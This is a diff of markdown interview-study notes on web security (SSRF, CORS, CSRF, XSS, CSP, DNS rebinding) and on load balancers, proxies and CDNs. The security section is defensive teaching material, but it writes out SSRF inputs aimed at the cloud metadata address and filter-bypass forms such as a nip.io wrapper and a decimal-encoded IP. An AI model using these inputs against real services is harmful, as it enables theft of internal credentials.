+ "edges":[{"from":"a","to":"app","label":"url=http://169.254…"},{"from":"app","to":"md","label":"GET creds"},{"from":"app","to":"db","style":"dashed"},{"from":"app","to":"a","label":"leaked keys","bend":40,"hl":true}],
+ "groups":[{"label":"Inside the network","nodes":["app","md","db"]}],
+ "caption":"The firewall trusts the server, so the attacker borrows the server's network position."}
+```
 
 Defences: allowlist destinations where possible; resolve DNS and block private, loopback, and link-local ranges, checking the resolved IP at connect time (to defeat DNS rebinding); disable redirects or re-check them; use IMDSv2 on AWS (requires a session token header); run fetchers in an isolated network segment.
 
@@ -2263,13 +3289,32 @@ The 2025 edition keeps Broken Access Control at number 1 (now absorbing SSRF), m
 
 ## Pitfalls
 
-- "We enabled CORS, so the API is protected." CORS restricts browsers reading responses; it is not authentication.
-- Relying on input blacklists instead of parameterisation and output encoding.
-- Hiding IDs instead of checking authorisation on every object access.
+> [!PITFALL] "We enabled CORS, so the API is protected"
+> CORS restricts browsers reading responses; it is not authentication.
+
+> [!PITFALL] Blacklists
+> Relying on input blacklists instead of parameterisation and output encoding.
+
+> [!PITFALL] Hidden IDs
+> Hiding IDs instead of checking authorisation on every object access.
+
+> [!DEEP] Browser security mechanisms experts reach for
+> - **Same-site vs same-origin**: SameSite cookies use "site" = scheme + registrable domain (eTLD+1, via the Public Suffix List). `a.example.com` and `b.example.com` are same-site, so a compromised or taken-over subdomain (dangling CNAME to a deleted cloud bucket) can mount CSRF that SameSite does not stop.
+> - **Lax-by-default caveat**: Chrome treats cookies without a SameSite attribute as Lax but, for compatibility, still sends cookies set in the last 2 minutes on top-level cross-site POSTs ("Lax+POST"). Set SameSite explicitly.
+> - **Fetch Metadata**: browsers send `Sec-Fetch-Site` (same-origin / same-site / cross-site / none), `Sec-Fetch-Mode` and `Sec-Fetch-Dest`. A tiny server-side "resource isolation policy" that rejects cross-site non-navigation requests blocks CSRF, XSSI and many cross-site leaks in a few lines.
+> - **Strict CSP**: allowlists of hosts are routinely bypassed (JSONP endpoints, script gadgets on CDNs). Google's guidance is nonce- or hash-based CSP with `'strict-dynamic'`: `script-src 'nonce-r4nd0m' 'strict-dynamic'; object-src 'none'; base-uri 'none'`. **Trusted Types** (`require-trusted-types-for 'script'`) make DOM sinks like `innerHTML` reject plain strings, killing DOM XSS by construction.
+> - **DNS rebinding**: a hostname first resolves to the attacker's server, then (TTL 0) to `127.0.0.1` or an internal IP, so the attacker's page becomes "same-origin" with an internal service. Defences: validate the `Host` header, require auth even on localhost services, and Private Network Access preflights in Chrome.
+> - **SSRF parser tricks**: `http://169.254.169.254.nip.io`, decimal IPs (`http://2852039166`), IPv6-mapped addresses, and redirects all bypass naive string checks. Resolve, then check the actual connected IP.
 
 ### Interview angle
 
-Expect "explain CORS and preflight", "CSRF vs XSS", "how do you prevent SQL injection?", and in design rounds "how would you protect this API?" (TLS, authN at gateway, per-object authZ checks, input validation, rate limiting, WAF, logging). Distinguish clearly: XSS runs attacker code in your origin; CSRF abuses the victim's cookies from another origin without reading anything.
+> [!INTERVIEW]
+> Expect "explain CORS and preflight", "CSRF vs XSS", "how do you prevent SQL injection?", and in design rounds "how would you protect this API?" (TLS, authN at gateway, per-object authZ checks, input validation, rate limiting, WAF, logging). Distinguish clearly: XSS runs attacker code in your origin; CSRF abuses the victim's cookies from another origin without reading anything.
+
+> [!REMEMBER]
+> - SOP blocks cross-origin reading, not sending; CORS is the server's opt-in for browsers to read.
+> - CSRF = forged request riding your cookies (SameSite, tokens); XSS = attacker script in your origin (encode, CSP).
+> - Parameterised queries stop SQL injection; allowlists + IP checks stop SSRF; check authZ on every object.
 
 ### Check yourself
 - What does the same-origin policy actually restrict? :: Reading responses and accessing DOM or storage of another origin; it does not stop sending cross-origin requests.
@@ -2291,6 +3336,9 @@ Expect "explain CORS and preflight", "CSRF vs XSS", "how do you prevent SQL inje
 # Load balancers, proxies, API gateways, and CDNs
 <!-- mins: 12 | tags: networks, load-balancing, proxy, api-gateway, cdn, system-design -->
 
+> [!TLDR]
+> The middle tier gives many servers one stable address. A reverse proxy acts for servers (a forward proxy acts for clients); an L4 load balancer spreads connections by IP and port, an L7 one parses HTTP and routes each request by path, header or cookie. API gateways add auth, quotas and transformation; CDNs are global fleets of caching reverse proxies that cut RTT by terminating close to users.
+
 ## The problem
 
 One server cannot handle millions of users and will eventually fail. You run many servers, but clients should see one stable address. Something in the middle must spread traffic, skip dead servers, and often handle cross-cutting work like TLS and auth. That middle tier is made of load balancers, proxies, gateways, and CDNs.
@@ -2311,6 +3359,9 @@ Reverse proxy (serves servers):
                                              \->[App server 2]
   Client sees the proxy's address, not the servers'.
 ```
+
+> [!ANALOGY]
+> A forward proxy is your personal assistant who makes calls for you, so the other side only sees the assistant's number. A reverse proxy is a company switchboard: you call one number and never learn which employee picked up.
 
 Forward proxy uses: corporate egress filtering and logging, caching, bypassing geo restrictions, anonymity. The client is configured to use it.
 
@@ -2338,6 +3389,24 @@ Terminates the client connection, parses HTTP, then opens (or reuses) its own co
 
 Since the backend sees the L7 balancer's IP, the original client IP is passed in `X-Forwarded-For` (or the standard `Forwarded` header, or the PROXY protocol for L4).
 
+```diagram
+{"type":"flow","title":"A typical L4 → L7 stack","gap":[220,86],"nodes":[
+ {"id":"c","label":"Clients","kind":"actor","col":0.5,"row":0},
+ {"id":"l4","label":"L4 balancer","sub":"IP:port, per connection","col":0.5,"row":1},
+ {"id":"a","label":"L7 proxy A","sub":"TLS, HTTP routing","col":0,"row":2,"hl":true},
+ {"id":"b","label":"L7 proxy B","sub":"TLS, HTTP routing","col":1,"row":2},
+ {"id":"api","label":"API pool","sub":"/api/*","col":0,"row":3},
+ {"id":"web","label":"Static / web","sub":"/static/*","col":1,"row":3}],
+ "edges":[{"from":"c","to":"l4","label":"TCP"},{"from":"l4","to":"a"},{"from":"l4","to":"b"},{"from":"a","to":"api","label":"per request"},{"from":"a","to":"web","style":"dashed"},{"from":"b","to":"api","style":"dashed"},{"from":"b","to":"web"}],
+ "caption":"L4 spreads connections cheaply and scales the L7 tier; L7 reads each request and picks a service."}
+```
+
+```diagram
+{"type":"compare","title":"L4 vs L7 load balancing","cols":[
+ {"title":"L4","points":["Sees IPs and ports only","Picks a backend per connection","TLS passthrough possible","Any protocol, very fast"],"verdict":"Raw speed, non-HTTP"},
+ {"title":"L7","points":["Parses HTTP: host, path, headers","Balances per request (gRPC-safe)","Terminates TLS, retries, rate limits","More CPU, holds certificates"],"verdict":"Smart HTTP routing","hl":true}]}
+```
+
 ## Balancing algorithms
 
 | Algorithm | Idea | Good for |
@@ -2351,9 +3420,11 @@ Since the backend sees the L7 balancer's IP, the original client IP is passed in
 
 ## Health checks and stickiness
 
-Active health checks probe each backend (`GET /healthz` every few seconds) and remove it after N failures. Passive checks watch real traffic for errors and timeouts (outlier detection). A good health endpoint checks the app can actually serve, without failing just because a shared dependency hiccups (or every backend gets ejected at once).
+Active health checks probe each backend (`GET /healthz` every few seconds) and remove it after N failures. Passive checks watch real traffic for errors and timeouts (outlier detection). > [!KEY] Health endpoints
+> A good health endpoint checks the app can actually serve, without failing just because a shared dependency hiccups (or every backend gets ejected at once).
 
-Sticky sessions pin a user to one backend via a cookie. This is needed for in-memory sessions or WebSockets but causes uneven load and lost sessions on failure. Prefer stateless servers with a shared session store.
+> [!PITFALL] Sticky sessions
+> Sticky sessions pin a user to one backend via a cookie. This is needed for in-memory sessions or WebSockets but causes uneven load and lost sessions on failure. Prefer stateless servers with a shared session store.
 
 Connection draining: when removing a backend (deploys, scale-in), stop sending new requests but let in-flight ones finish.
 
@@ -2387,19 +3458,54 @@ A CDN is a globally distributed fleet of reverse proxies with caches, in points 
 4. Dynamic content benefits too: the edge keeps warm, persistent connections to the origin over optimised routes, avoiding fresh TCP and TLS handshakes over long distances.
 5. Extras: DDoS absorption, WAF, image optimisation, and edge compute (running code at the PoP).
 
+```diagram
+{"type":"flow","title":"CDN request path","gap":[170,90],"nodes":[
+ {"id":"u","label":"User in Chennai","kind":"actor","col":0,"row":0},
+ {"id":"p","label":"Chennai PoP","sub":"anycast, TLS ends here","kind":"cache","col":1,"row":0,"hl":true},
+ {"id":"s","label":"Origin shield","sub":"regional tier","kind":"cache","col":2,"row":0},
+ {"id":"o","label":"Origin","sub":"Virginia","kind":"store","col":2,"row":1}],
+ "edges":[{"from":"u","to":"p","label":"10 ms RTT"},{"from":"p","to":"s","label":"miss","style":"dashed"},{"from":"s","to":"o","label":"miss (coalesced)","style":"dashed"},{"from":"p","to":"u","label":"hit","bend":-30,"hl":true}],
+ "caption":"Most requests end at the PoP; misses travel over warm, pooled connections and are collapsed at the shield."}
+```
+
 ## Worked example: why a CDN cuts latency
 
 User in Chennai, origin in Virginia, RTT about 230 ms. A cold HTTPS fetch needs TCP + TLS + request = 3 RTTs, about 690 ms. With a Chennai PoP at 10 ms RTT and a cache hit: 3 x 10 = 30 ms. Even on a miss, the edge-to-origin connection is already warm, so the user pays roughly 30 ms + 230 ms.
 
+```diagram
+{"type":"bars","title":"Cold HTTPS fetch, Chennai user","unit":"ms","items":[
+ {"label":"Direct to Virginia","value":690},
+ {"label":"CDN miss (warm origin link)","value":260},
+ {"label":"CDN hit","value":30,"hl":true}]}
+```
+
 ## Pitfalls
 
-- Using an L4 balancer for gRPC and finding one backend at 100% while others idle.
-- Trusting `X-Forwarded-For` from the internet; only trust it from your own proxies.
-- Health checks that call the database, ejecting every backend when the database blips.
+> [!PITFALL] gRPC behind L4
+> Using an L4 balancer for gRPC and finding one backend at 100% while others idle.
+
+> [!PITFALL] Trusting X-Forwarded-For
+> Trusting `X-Forwarded-For` from the internet; only trust it from your own proxies.
+
+> [!PITFALL] Deep health checks
+> Health checks that call the database, ejecting every backend when the database blips.
+
+> [!DEEP] How big balancers actually work
+> - **Power of two choices**: assigning each request to a random server gives a maximum load of about \( \frac{\ln n}{\ln \ln n} \) on \( n \) servers (for \( n \) requests); picking two at random and choosing the less loaded drops it to about \( \frac{\ln \ln n}{\ln 2} \), an exponential improvement (Azar et al. 1994, Mitzenmacher 2001). It needs only stale, local load information, which is why Envoy and NGINX offer it.
+> - **Maglev** (Google, NSDI 2016): a software L4 balancer on commodity Linux servers. Routers spread packets across Maglev machines with ECMP; each machine uses a consistent-hashing lookup table so every Maglev picks the same backend for a 5-tuple, and a backend change remaps only a small fraction of connections. Responses use direct server return, skipping the balancer.
+> - **Retry storms**: if every layer retries 3 times, a 5-layer call tree can multiply load by \( 3^5 = 243 \) during an outage. Use retry budgets (e.g. retries ≤ 10-20% of requests), only retry idempotent calls, add jittered exponential backoff, and honour `Retry-After`.
+> - **Outlier detection and panic thresholds**: Envoy ejects hosts with consecutive 5xx or high latency, but if too many hosts are ejected (above a "panic threshold"), it routes to all hosts anyway, since partial capacity beats none.
+> - **Control planes**: modern proxies (Envoy) are configured dynamically over xDS APIs, so endpoints, routes and certificates change without restarts; service meshes are this pattern applied to every service-to-service hop.
 
 ### Interview angle
 
-System design rounds always include this tier. Be ready for "L4 vs L7?", "reverse proxy vs API gateway?", "how does the load balancer know a server is down?", "how do you avoid a single point of failure?", and "how does a CDN decide which PoP serves me?".
+> [!INTERVIEW]
+> System design rounds always include this tier. Be ready for "L4 vs L7?", "reverse proxy vs API gateway?", "how does the load balancer know a server is down?", "how do you avoid a single point of failure?", and "how does a CDN decide which PoP serves me?".
+
+> [!REMEMBER]
+> - Forward proxy acts for clients; reverse proxy acts for servers.
+> - L4 = per connection, by IP/port; L7 = per request, by HTTP content (needed for gRPC).
+> - CDN = anycast/DNS to a nearby PoP, TLS at the edge, shield + coalescing in front of the origin.
 
 ### Check yourself
 - What is the core difference between a forward and a reverse proxy? :: A forward proxy acts for clients (servers see the proxy); a reverse proxy acts for servers (clients see the proxy).
